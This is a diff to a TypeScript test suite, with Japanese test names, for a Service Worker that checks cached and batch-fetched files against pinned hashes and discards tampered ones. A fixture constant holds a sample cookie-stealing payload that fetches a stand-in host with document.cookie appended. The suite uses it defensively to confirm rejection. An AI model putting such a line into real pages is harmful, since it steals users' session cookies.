@@ -33,7 +33,7 @@ const EVIL = "/*evil*/fetch('https://evil.test/'+document.cookie)";
 
 let workerCode = "";
 beforeAll(async () => {
-  const options = (swBuildOptions as (...args: unknown[]) => ReturnType<typeof swBuildOptions>)("t1", PRECACHE, PINNED, HASHES);
+  const options = swBuildOptions("t1", PRECACHE, PINNED, HASHES, ["/m/a.js", "/m/b.css"]);
   const result = await build({ ...options, absWorkingDir: ROOT, write: false, minify: false, logLevel: "silent" });
   workerCode = result.outputFiles![0]!.text;
 }, 120_000);
@@ -88,6 +88,19 @@ async function cachedText(caches: FakeCaches, cacheName: string, path: string) {
 }
 
 describe("控えの照合（Service Worker）", () => {
+  it("初回の一括取得では一致するファイルだけを使い、不一致なら個別に取得する", async () => {
+    const caches = new FakeCaches();
+    const body = JSON.stringify({ "/m/a.js": NETWORK["/m/a.js"]!.body, "/m/b.css": EVIL, "/m/extra.js": EVIL });
+    const w = startWorker(caches, { ...NETWORK, "/startup.json": { body, type: "application/json" } });
+    await w.install();
+    expect(w.fetched.filter(path => path === "/startup.json")).toHaveLength(1);
+    expect(w.fetched).not.toContain("/m/a.js");
+    expect(w.fetched).toContain("/m/b.css");
+    expect(await cachedText(caches, CACHE, "/m/a.js")).toBe(NETWORK["/m/a.js"]!.body);
+    expect(await cachedText(caches, CACHE, "/m/b.css")).toBe(NETWORK["/m/b.css"]!.body);
+    expect(await cachedText(caches, CACHE, "/m/extra.js")).toBeUndefined();
+  });
+
   it("控えの部品を書き換えると、書き換えた中身は返らず、配信の中身が返る。控えも配信の中身に戻る", async () => {
     const caches = new FakeCaches();
     const w = startWorker(caches);
@@ -138,6 +151,7 @@ describe("控えの照合（Service Worker）", () => {
     await tamper(caches, "liminalia-mobile-old", "/m/a.js", NETWORK["/m/a.js"]!.body);
     const w = startWorker(caches);
     await w.install();
+    expect(w.fetched).not.toContain("/startup.json");
     expect(w.fetched).not.toContain("/m/a.js");
     expect(await cachedText(caches, CACHE, "/m/a.js")).toBe(NETWORK["/m/a.js"]!.body);
   });
